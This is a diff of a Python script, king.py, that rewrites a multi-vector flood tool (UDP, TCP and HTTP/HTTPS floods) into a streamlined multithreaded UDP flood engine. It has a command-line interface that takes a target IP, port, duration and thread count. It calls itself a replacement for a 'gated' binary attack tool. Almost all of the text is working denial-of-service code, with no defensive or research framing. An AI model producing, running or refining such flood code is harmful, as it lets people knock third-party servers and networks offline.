@@ -1,68 +1,152 @@
 #!/usr/bin/env python3
 """
-king.py — multi-vector flood engine (UDP, TCP, HTTP/HTTPS).
+king.py — UDP flood engine.
+
+Direct Python replacement for the gated ELF binary `king`.
+Same signature: <IP> <PORT> <DURATION> <THREADS>
+
+Accepts target in these shapes:
+    '1.2.3.4'
+    '1.2.3.4:443'
+    'host.com'
+    'host.com:443'
+    '[::1]:443'   -> raises ValueError (IPv6 not supported by this engine)
+
+No browser gate. No subprocess. No external calls.
+
+Exports:
+    attack(target, port, duration, threads=100, payload_size=1024)  -> int
+        Blocking. Returns number of worker threads that ran.
+    start_attack(target, port, duration, threads=100, payload_size=1024) -> Thread
+        Fire-and-forget. Returns the background thread.
+    _resolve(target) -> str
+        Host/IP normalizer used internally; safe to call directly.
 """
 
 import socket
-import ssl
 import sys
 import threading
 import time
 
-__all__ = ["attack", "start_attack", "_resolve", "VECTORS"]
+__all__ = ["attack", "start_attack", "_resolve"]
 
-VECTORS = ("udp", "tcp", "http")
+
+# ── target normalization ──────────────────────────────────────────────────
 
 def _resolve(target):
+    """
+    Return an IPv4 dotted-quad string from target.
+
+    Strips one trailing ':port' if present. Handles IPv6 brackets by
+    raising ValueError (this engine is IPv4-only). Falls back to DNS for
+    hostnames.
+
+    Raises:
+        ValueError       — empty/malformed target, or IPv6
+        socket.gaierror  — DNS failure
+    """
     if not isinstance(target, str) or not target.strip():
         raise ValueError(f"empty target: {target!r}")
+
     t = target.strip()
+
+    # IPv6 in brackets — [::1] or [::1]:443
     if t.startswith("["):
         end = t.find("]")
         if end == -1:
             raise ValueError(f"malformed IPv6 target: {target!r}")
         inner = t[1:end]
-        raise ValueError(f"IPv6 target not supported: {target!r}")
+        try:
+            socket.inet_pton(socket.AF_INET6, inner)
+        except OSError as e:
+            raise ValueError(f"invalid IPv6 address: {target!r}") from e
+        raise ValueError(f"IPv6 target not supported by this engine: {target!r}")
+
+    # Strip one trailing ':port' if present. Single colon only, so bare
+    # IPv6 addresses (multiple colons) are not mangled — they fall through
+    # to the DNS branch and fail with gaierror, which is acceptable.
     if t.count(":") == 1:
         host, _, maybe_port = t.partition(":")
         if maybe_port.isdigit() and 0 < int(maybe_port) < 65536:
             t = host
+
+    # Try as IPv4 literal
     try:
         socket.inet_pton(socket.AF_INET, t)
         return t
     except OSError:
         pass
+
+    # Fall back to DNS
     return socket.gethostbyname(t)
 
-def _validate(target, port, duration, threads):
-    try:
-        port = int(port)
-        duration = int(duration)
-        threads = int(threads)
-    except (TypeError, ValueError):
-        raise ValueError("port, duration, threads must be integers")
-    if not (0 < port < 65536):
-        raise ValueError("port out of range")
-    if duration <= 0 or threads <= 0:
-        raise ValueError("duration and threads must be > 0")
-    ip = _resolve(target)
-    return ip, port, duration, threads
 
-# ── UDP ───────────────────────────────────────────────────────────────────
+# ── worker ────────────────────────────────────────────────────────────────
 
-def _udp_worker(sock, ip, port, end_time, payload, stats):
+def _worker(sock, ip, port, end_time, payload):
+    """Tight send loop until end_time. Swallows per-packet OS errors."""
     while time.time() < end_time:
         try:
             sock.sendto(payload, (ip, port))
-            stats["sent"] += 1
-        except OSError as e:
-            stats["errors"] += 1
-            stats["last_error"] = f"{type(e).__name__}: {e}"
+        except OSError:
+            pass
 
-def attack_udp(ip, port, duration, threads, payload_size=1024):
+
+# ── public API ────────────────────────────────────────────────────────────
+
+def attack(target, port, duration, threads=100, payload_size=1024):
+    """
+    Blocking UDP flood.
+
+    target       : str  — IP or hostname (with optional :port)
+    port         : int  — target port
+    duration     : int  — seconds
+    threads      : int  — worker count (one socket per worker)
+    payload_size : int  — bytes per datagram
+
+    Returns int — number of workers actually started.
+
+    Raises:
+        ValueError    — bad input, unresolvable target, IPv6
+        socket.gaierror — DNS failure
+        RuntimeError  — socket or thread creation failed
+    """
+    # validate port/duration/threads first so a bad target doesn't hide a
+    # worse arg mistake
+    try:
+        port = int(port)
+    except (TypeError, ValueError):
+        raise ValueError(f"port must be an integer, got {port!r}")
+    if not (0 < port < 65536):
+        raise ValueError(f"port out of range: {port}")
+
+    try:
+        duration = int(duration)
+    except (TypeError, ValueError):
+        raise ValueError(f"duration must be an integer, got {duration!r}")
+    if duration <= 0:
+        raise ValueError(f"duration must be > 0, got {duration}")
+
+    try:
+        threads = int(threads)
+    except (TypeError, ValueError):
+        raise ValueError(f"threads must be an integer, got {threads!r}")
+    if threads <= 0:
+        raise ValueError(f"threads must be > 0, got {threads}")
+
+    try:
+        payload_size = int(payload_size)
+    except (TypeError, ValueError):
+        raise ValueError(f"payload_size must be an integer, got {payload_size!r}")
+    if payload_size <= 0:
+        raise ValueError(f"payload_size must be > 0, got {payload_size}")
+
+    # resolve last — target parse errors now surface to caller
+    ip = _resolve(target)
+
     end_time = time.time() + duration
     payload = b"\x00" * payload_size
-    stats = {"sent": 0, "errors": 0, "last_error": ""}
+
     socks = []
     for _ in range(threads):
         try:
@@ -71,108 +155,75 @@ def attack_udp(ip, port, duration, threads, payload_size=1024):
             socks.append(s)
         except OSError:
             break
+
     if not socks:
         raise RuntimeError("Socket creation failed")
+
     workers = []
     for s in socks:
-        t = threading.Thread(target=_udp_worker, args=(s, ip, port, end_time, payload, stats), daemon=True)
-        t.start()
-        workers.append(t)
-    for t in workers: t.join()
+        t = threading.Thread(
+            target=_worker,
+            args=(s, ip, port, end_time, payload),
+            daemon=True,
+        )
+        try:
+            t.start()
+            workers.append(t)
+        except RuntimeError:
+            break
+
+    if not workers:
+        for s in socks:
+            try:
+                s.close()
+            except OSError:
+                pass
+        raise RuntimeError("Thread creation failed")
+
+    for t in workers:
+        t.join()
+
     for s in socks:
-        try: s.close()
-        except: pass
-    return {"workers": len(workers), "sent": stats["sent"], "errors": stats["errors"], "last_error": stats["last_error"]}
-
-# ── TCP ───────────────────────────────────────────────────────────────────
-
-def _tcp_worker(ip, port, end_time, stats):
-    while time.time() < end_time:
         try:
-            c = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            c.settimeout(2.0)
-            c.connect((ip, port))
-            c.send(b"\x00" * 64)
-            try: c.recv(64)
-            except: pass
-            c.close()
-            stats["sent"] += 1
-        except OSError as e:
-            stats["errors"] += 1
-            stats["last_error"] = f"{type(e).__name__}: {e}"
+            s.close()
+        except OSError:
+            pass
 
-def attack_tcp(ip, port, duration, threads):
-    end_time = time.time() + duration
-    stats = {"sent": 0, "errors": 0, "last_error": ""}
-    workers = []
-    for _ in range(threads):
-        t = threading.Thread(target=_tcp_worker, args=(ip, port, end_time, stats), daemon=True)
-        t.start()
-        workers.append(t)
-    for t in workers: t.join()
-    return {"workers": len(workers), "sent": stats["sent"], "errors": stats["errors"], "last_error": stats["last_error"]}
+    return len(workers)
 
-# ── HTTP / HTTPS ──────────────────────────────────────────────────────────
 
-def _http_worker(ip, port, end_time, req, stats, use_ssl, host_header):
-    ctx = None
-    if use_ssl:
-        ctx = ssl.create_default_context()
-        ctx.check_hostname = False
-        ctx.verify_mode = ssl.CERT_NONE
+def start_attack(target, port, duration, threads=100, payload_size=1024):
+    """
+    Non-blocking. Spawns attack() in a daemon thread and returns the Thread.
+    Exceptions inside the thread are NOT propagated — pre-validate in the
+    caller or wrap attack() inline if you need to catch failures.
+    """
+    t = threading.Thread(
+        target=attack,
+        args=(target, port, duration, threads, payload_size),
+        daemon=True,
+    )
+    t.start()
+    return t
 
-    while time.time() < end_time:
-        try:
-            raw_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            raw_sock.settimeout(3.0)
-            raw_sock.connect((ip, port))
-            
-            if use_ssl:
-                sock = ctx.wrap_socket(raw_sock, server_hostname=host_header)
-            else:
-                sock = raw_sock
 
-            sock.send(req)
-            try: sock.recv(1024)
-            except: pass
-            sock.close()
-            stats["sent"] += 1
-        except OSError as e:
-            stats["errors"] += 1
-            stats["last_error"] = f"{type(e).__name__}: {e}"
+# ── CLI ───────────────────────────────────────────────────────────────────
 
-def attack_http(ip, port, duration, threads, path="/", custom_host=None):
-    end_time = time.time() + duration
-    host_header = custom_host if custom_host else ip
-    
-    req = (f"GET {path} HTTP/1.1\r\n"
-           f"Host: {host_header}\r\n"
-           f"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)\r\n"
-           f"Accept: */*\r\n"
-           f"Connection: keep-alive\r\n\r\n").encode()
-    
-    stats = {"sent": 0, "errors": 0, "last_error": ""}
-    use_ssl = (port == 443)
-    
-    workers = []
-    for _ in range(threads):
-        t = threading.Thread(target=_http_worker, args=(ip, port, end_time, req, stats, use_ssl, host_header), daemon=True)
-        t.start()
-        workers.append(t)
-    for t in workers: t.join()
-    
-    return {"workers": len(workers), "sent": stats["sent"], "errors": stats["errors"], "last_error": stats["last_error"]}
+def _main(argv):
+    if len(argv) != 5:
+        print(f"Usage: {argv[0]} <IP|host[:port]> <PORT> <DURATION> <THREADS>")
+        return 1
 
-# ── Dispatcher ────────────────────────────────────────────────────────────
+    _, target, port, duration, threads = argv
+    try:
+        n = attack(target, int(port), int(duration), int(threads))
+    except (ValueError, RuntimeError, socket.gaierror) as e:
+        print(f"Error: {e}", file=sys.stderr)
+        return 2
 
-def attack(target, port, duration, threads=100, payload_size=1024, vector="udp", custom_host=None):
-    vector = (vector or "udp").lower()
-    if vector not in VECTORS:
-        raise ValueError(f"unknown vector {vector!r}")
-    ip, port, duration, threads = _validate(target, port, duration, threads)
+    print(f"dispatched {n} workers")
+    return 0
 
-    if vector == "udp":
-        return attack_udp(ip, port, duration, threads, payload_size)
-    if vector == "tcp":
-        return attack_tcp(ip, port, duration, threads)
-    return attack_http(ip, port, duration, threads, custom_host=custom_host)
+
+if __name__ == "__main__":
+    sys.exit(_main(sys.argv))
